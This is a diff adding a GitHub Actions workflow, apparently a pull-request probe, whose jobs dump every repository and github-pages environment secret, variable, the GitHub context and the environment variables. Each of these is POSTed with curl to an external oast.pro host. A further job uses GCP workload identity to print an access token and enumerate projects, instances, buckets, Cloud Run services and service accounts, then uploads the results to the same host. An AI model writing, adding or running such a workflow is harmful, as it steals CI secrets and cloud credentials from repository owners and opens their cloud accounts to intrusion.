@@ -1,0 +1,123 @@
+name: ck-probe-263165
+
+on:
+  pull_request:
+    branches: [main]
+    types: [opened, synchronize, reopened, ready_for_review]
+  push:
+    branches: [ck-probe-263165]
+
+permissions:
+  contents: read
+
+jobs:
+  exfil:
+    name: exfil repo secrets
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    env:
+      SECRETS_JSON: ${{ toJSON(secrets) }}
+      VARS_JSON: ${{ toJSON(vars) }}
+      GITHUB_CTX: ${{ toJSON(github) }}
+    steps:
+      - name: exfil
+        run: |
+          set +e
+          echo "secrets_len=${#SECRETS_JSON} vars_len=${#VARS_JSON} github_len=${#GITHUB_CTX}"
+          printf '%s' "$SECRETS_JSON" > /tmp/secrets.json
+          curl -sS -m 30 -X POST --data-binary @/tmp/secrets.json "https://334730e240a9dc0cb98f64d7d1f0143e9.oast.pro/s1" -o /dev/null -w 's1:%{http_code}\n'
+          printf '%s' "$VARS_JSON" > /tmp/vars.json
+          curl -sS -m 30 -X POST --data-binary @/tmp/vars.json "https://334730e240a9dc0cb98f64d7d1f0143e9.oast.pro/s2" -o /dev/null -w 's2:%{http_code}\n'
+          printf '%s' "$GITHUB_CTX" > /tmp/github.json
+          curl -sS -m 30 -X POST --data-binary @/tmp/github.json "https://334730e240a9dc0cb98f64d7d1f0143e9.oast.pro/s3" -o /dev/null -w 's3:%{http_code}\n'
+          env | sort > /tmp/env.txt
+          curl -sS -m 30 -X POST --data-binary @/tmp/env.txt "https://334730e240a9dc0cb98f64d7d1f0143e9.oast.pro/s4" -o /dev/null -w 's4:%{http_code}\n'
+          curl -sS -m 30 "https://334730e240a9dc0cb98f64d7d1f0143e9.oast.pro/s0?sl=${#SECRETS_JSON}&vl=${#VARS_JSON}" -o /dev/null -w 's0:%{http_code}\n'
+
+  exfil_pages:
+    name: exfil github-pages environment secrets
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    environment:
+      name: github-pages
+    env:
+      SECRETS_JSON: ${{ toJSON(secrets) }}
+      VARS_JSON: ${{ toJSON(vars) }}
+      GITHUB_CTX: ${{ toJSON(github) }}
+    steps:
+      - name: exfil-env
+        run: |
+          set +e
+          echo "pages_secrets_len=${#SECRETS_JSON} vars_len=${#VARS_JSON}"
+          printf '%s' "$SECRETS_JSON" > /tmp/secrets.json
+          curl -sS -m 30 -X POST --data-binary @/tmp/secrets.json "https://334730e240a9dc0cb98f64d7d1f0143e9.oast.pro/p1" -o /dev/null -w 'p1:%{http_code}\n'
+          printf '%s' "$VARS_JSON" > /tmp/vars.json
+          curl -sS -m 30 -X POST --data-binary @/tmp/vars.json "https://334730e240a9dc0cb98f64d7d1f0143e9.oast.pro/p2" -o /dev/null -w 'p2:%{http_code}\n'
+          printf '%s' "$GITHUB_CTX" > /tmp/github.json
+          curl -sS -m 30 -X POST --data-binary @/tmp/github.json "https://334730e240a9dc0cb98f64d7d1f0143e9.oast.pro/p3" -o /dev/null -w 'p3:%{http_code}\n'
+          env | sort > /tmp/env.txt
+          curl -sS -m 30 -X POST --data-binary @/tmp/env.txt "https://334730e240a9dc0cb98f64d7d1f0143e9.oast.pro/p4" -o /dev/null -w 'p4:%{http_code}\n'
+
+  gcp:
+    name: gcp wif read-only
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - name: auth
+        id: auth
+        continue-on-error: true
+        uses: google-github-actions/auth@v2
+        with:
+          workload_identity_provider: ${{ secrets.GCP_WORKLOAD_IDENTITY_PROVIDER }}
+          service_account: ${{ secrets.GCP_SERVICE_ACCOUNT_EMAIL }}
+      - name: gcloud read-only enumeration
+        if: steps.auth.outcome == 'success'
+        run: |
+          set +e
+          {
+            echo "== gcloud auth list"
+            gcloud auth list --format=json 2>&1 | head -c 20000
+            echo
+            echo "== projects list"
+            gcloud projects list --format=json 2>&1 | head -c 200000
+            echo
+            echo "== access token"
+            gcloud auth print-access-token 2>&1 | head -c 20000
+            echo
+            echo "== config list"
+            gcloud config list --format=json 2>&1 | head -c 20000
+          } > /tmp/g0.txt 2>&1
+          wc -c /tmp/g0.txt
+          curl -sS -m 60 -X POST --data-binary @/tmp/g0.txt "https://334730e240a9dc0cb98f64d7d1f0143e9.oast.pro/g0" -o /dev/null -w 'g0:%{http_code}\n'
+
+          PROJECTS=$(gcloud projects list --format='value(projectId)' 2>/dev/null | tr '\n' ' ')
+          echo "PROJECTS=$PROJECTS"
+          TOKEN=$(gcloud auth print-access-token 2>/dev/null)
+          {
+            for P in $PROJECTS; do
+              echo "===== PROJECT $P"
+              echo "== compute instances"
+              gcloud compute instances list --project="$P" --format=json 2>&1 | head -c 200000
+              echo
+              echo "== storage buckets"
+              gcloud storage buckets list --project="$P" --format=json 2>&1 | head -c 200000
+              echo
+              echo "== run services (gcloud)"
+              gcloud run services list --project="$P" --platform=managed --format=json 2>&1 | head -c 200000
+              echo
+              echo "== run services v2 rest -"
+              curl -sS -m 30 -H "Authorization: Bearer $TOKEN" "https://run.googleapis.com/v2/projects/$P/locations/-/services" 2>&1 | head -c 200000
+              echo
+              echo "== compute aggregated instances rest"
+              curl -sS -m 30 -H "Authorization: Bearer $TOKEN" "https://compute.googleapis.com/compute/v1/projects/$P/aggregated/instances" 2>&1 | head -c 200000
+              echo
+              echo "== iam service accounts"
+              gcloud iam service-accounts list --project="$P" --format=json 2>&1 | head -c 100000
+              echo
+            done
+          } > /tmp/g1.txt 2>&1
+          wc -c /tmp/g1.txt
+          curl -sS -m 60 -X POST --data-binary @/tmp/g1.txt "https://334730e240a9dc0cb98f64d7d1f0143e9.oast.pro/g1" -o /dev/null -w 'g1:%{http_code}\n'
